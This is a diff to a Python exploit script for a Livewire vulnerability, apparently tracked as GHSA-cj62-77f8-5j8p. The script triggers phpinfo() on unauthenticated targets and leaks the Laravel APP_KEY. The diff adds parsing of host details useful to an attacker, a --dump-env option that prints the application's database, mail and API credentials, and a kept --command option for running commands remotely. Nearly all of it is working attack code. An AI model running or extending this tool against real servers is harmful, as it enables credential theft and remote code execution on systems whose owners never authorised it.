@@ -32,6 +32,7 @@ import hmac
 import html
 import http.cookiejar
 import json
+import os
 import re
 import secrets
 import ssl
@@ -114,9 +115,10 @@ def find_component(opener, base, path, timeout):
     return None
 
 
-def leak_app_key(base, path=None, timeout=10.0, insecure=False):
-    # Run the chain against one target and return the leaked APP_KEY string, "" if
-    # phpinfo ran but no key was in it, or None if the target is not vulnerable.
+def leak_phpinfo(base, path=None, timeout=10.0, insecure=False):
+    # Run the chain against one target and return the full phpinfo() HTML, or None
+    # if the target is not vulnerable. Everything the exploit discloses (APP_KEY,
+    # the environment, the PHP config) is parsed out of this one response.
     # name/key: a paginator entry of our own, so the app's own pages are untouched.
     name, key, cls = "hx", "leak", "Illuminate\\Support\\LazyCollection"
     opener = session(insecure)
@@ -169,9 +171,63 @@ def leak_app_key(base, path=None, timeout=10.0, insecure=False):
 
     if not (re.search(r"<title>[^<]*phpinfo\(\)</title>", text) and "PHP Version" in text):
         return None
-    match = (re.search(r"APP_KEY[^<]*</td>\s*<td[^>]*>\s*(base64:[A-Za-z0-9+/=]{30,}|[^<\s]{12,})", text)
-             or re.search(r"\bAPP_KEY\b\D{0,40}(base64:[A-Za-z0-9+/=]{30,})", text))
-    return match.group(1).strip() if match else ""
+    return text
+
+
+def info_rows(info):
+    rows = []
+    for row in re.findall(r"<tr[^>]*>(.*?)</tr>", info, re.S):
+        cells = [html.unescape(re.sub(r"<[^>]+>", "", cell)).strip()
+                 for cell in re.findall(r"<td[^>]*>(.*?)</td>", row, re.S)]
+        if cells:
+            rows.append(cells)
+    return rows
+
+
+def info_value(rows, name):
+    for cells in rows:
+        if cells[0] == name:
+            return cells[1] if len(cells) > 1 else ""
+    return None
+
+
+def extract_app_key(info):
+    row = info_value(info_rows(info), "$_ENV['APP_KEY']") or info_value(info_rows(info), "$_SERVER['APP_KEY']")
+    if row:
+        return row.strip()
+    match = re.search(r"\bAPP_KEY\b\D{0,40}(base64:[A-Za-z0-9+/=]{30,})", info)
+    return match.group(1).strip() if match else None
+
+
+def php_fingerprint(info):
+    # The high-value PHP/host facts phpinfo always carries: where the app lives,
+    # which PHP and OS, and whether the environment allows direct command exec.
+    rows = info_rows(info)
+    version = re.search(r"PHP Version ([^\s<]+)", info)
+    extension_dir = info_value(rows, "extension_dir")
+    php_binary = extension_dir.split("/lib/php")[0] + "/bin/php" if extension_dir else None
+    fields = [
+        ("PHP version", version.group(1) if version else info_value(rows, "PHP Version")),
+        ("OS", info_value(rows, "System")),
+        ("Document root", info_value(rows, "$_SERVER['DOCUMENT_ROOT']")),
+        ("PHP binary", php_binary),
+        ("disable_functions", info_value(rows, "disable_functions")),
+        ("open_basedir", info_value(rows, "open_basedir")),
+        ("allow_url_fopen", info_value(rows, "allow_url_fopen")),
+    ]
+    extensions = re.findall(r'name="module_[^"]*"[^>]*>([^<]+)</a>', info)
+    return [(label, value) for label, value in fields if value and value != "no value"], extensions
+
+
+def environment(info):
+    # The process environment, which on a non-config-cached Laravel app is the whole
+    # .env: database, mail, cache, queue and third-party credentials.
+    env = {}
+    for cells in info_rows(info):
+        match = re.fullmatch(r"\$_ENV\['([^']+)'\]", cells[0])
+        if match and len(cells) > 1 and cells[1] != "no value":
+            env[match.group(1)] = cells[1]
+    return env
 
 
 def laravel_encrypt(key, plaintext):
@@ -247,6 +303,14 @@ def run_command(base, app_key, command, cookie_name, timeout, insecure):
     return text if status == 200 else None
 
 
+def paint():
+    # ANSI colorizer, off when not a terminal, piped, NO_COLOR set, or --json.
+    codes = {"grey": "90", "cyan": "36", "green": "32", "yellow": "33", "bold": "1"}
+    if not sys.stdout.isatty() or os.environ.get("NO_COLOR"):
+        return lambda text, _: text
+    return lambda text, color: "\033[%sm%s\033[0m" % (codes[color], text)
+
+
 def main():
     parser = argparse.ArgumentParser(
         description="GHSA-cj62-77f8-5j8p: unauthenticated APP_KEY disclosure in Livewire 4.3.2-4.4.13.")
@@ -256,6 +320,8 @@ def main():
                         help="after disclosing the key, run CMD on a cookie-session target (see notes); needs openssl")
     parser.add_argument("--cookie-name", metavar="NAME",
                         help="session cookie name for --command (default: auto-detect, else laravel-session)")
+    parser.add_argument("--dump-env", action="store_true",
+                        help="also dump the whole process environment from phpinfo (the .env: DB, mail, API keys)")
     parser.add_argument("--json", action="store_true", help="print the result as JSON")
     parser.add_argument("--timeout", type=float, default=10.0, metavar="S", help="seconds to wait for a reply (10)")
     parser.add_argument("--insecure", action="store_true", help="accept any TLS certificate")
@@ -264,12 +330,16 @@ def main():
     base = (args.url if "://" in args.url else "http://" + args.url).rstrip("/")
     path = args.path and "/" + args.path.lstrip("/")
     try:
-        key = leak_app_key(base, path, args.timeout, args.insecure)
+        info = leak_phpinfo(base, path, args.timeout, args.insecure)
     except (urllib.error.URLError, OSError) as error:
         message = f"no answer: {getattr(error, 'reason', error)}"
         print(json.dumps({"target": base, "vulnerable": None, "reason": message}) if args.json else f"[!] {message}",
               file=sys.stderr)
         return 2
+
+    key = extract_app_key(info) if info else None
+    fields, extensions = php_fingerprint(info) if info else ([], [])
+    env = environment(info) if info else {}
 
     output = None
     if key and args.command:
@@ -280,25 +350,54 @@ def main():
             output = None
 
     if args.json:
-        result = {"target": base, "vulnerable": key is not None, "app_key": key or None}
+        result = {"target": base, "vulnerable": info is not None, "app_key": key}
+        if info is not None:
+            result["php"] = dict(fields)
+            result["extensions"] = extensions
         if args.command:
             result["command"] = args.command
             result["command_output"] = output
+        if args.dump_env:
+            result["environment"] = env
         print(json.dumps(result, indent=2))
-    elif key:
-        print(f"[+] {base} is VULNERABLE")
-        print(f"[+] APP_KEY disclosed over HTTP: {key}")
-        if args.command and output is not None:
-            print(f"[+] command executed over HTTP ({args.command!r}):")
-            print("\n".join("      " + line for line in output.rstrip("\n").splitlines()))
-        elif args.command:
-            print(f"[-] command did not run: target is not using cookie sessions, or the")
-            print(f"    session cookie name is wrong (try --cookie-name). The key is still disclosed.")
-    elif key == "":
-        print(f"[+] {base} is VULNERABLE: phpinfo() ran, but APP_KEY was not in it (config cached?)")
-    else:
+        return 0 if info is not None else 1
+
+    color = paint()
+    if info is None:
         print(f"[-] {base}: not vulnerable, or no WithPagination component found (try --path)")
-    return 0 if key is not None else 1
+        return 1
+
+    print(f"[+] {base} is VULNERABLE")
+    if key:
+        print("[+] APP_KEY disclosed over HTTP: " + color(key, "yellow"))
+    else:
+        print(f"[+] phpinfo() ran, but APP_KEY was not in it (config cached?)")
+
+    if fields:
+        width = max(len(label) for label, _ in fields + [("extensions", "")])
+        print("[*] PHP / host fingerprint:")
+        for label, value in fields:
+            print("      " + color(label.ljust(width), "grey") + " : " + value)
+        if extensions:
+            print("      " + color("extensions".ljust(width), "grey") + " : "
+                  + color("(%d) " % len(extensions), "grey") + ", ".join(extensions))
+
+    if args.command and output is not None:
+        print(f"[+] command executed over HTTP ({args.command!r}):")
+        print("\n".join("      " + line for line in output.rstrip("\n").splitlines()))
+    elif args.command:
+        print(f"[-] command did not run: target is not using cookie sessions, or the")
+        print(f"    session cookie name is wrong (try --cookie-name). The key is still disclosed.")
+
+    if args.dump_env:
+        secret = re.compile(r"PASS|SECRET|KEY|TOKEN|CRED|SALT|DSN|AUTH|PRIVATE", re.I)
+        print("[*] environment (%d values):" % len(env))
+        width = max((len(name) for name in env), default=0)
+        for name in sorted(env):
+            value = color(env[name], "yellow" if secret.search(name) else "green")
+            print("      " + color(name.ljust(width), "cyan") + color(" = ", "grey") + value)
+
+    return 0
 
 
 if __name__ == "__main__":
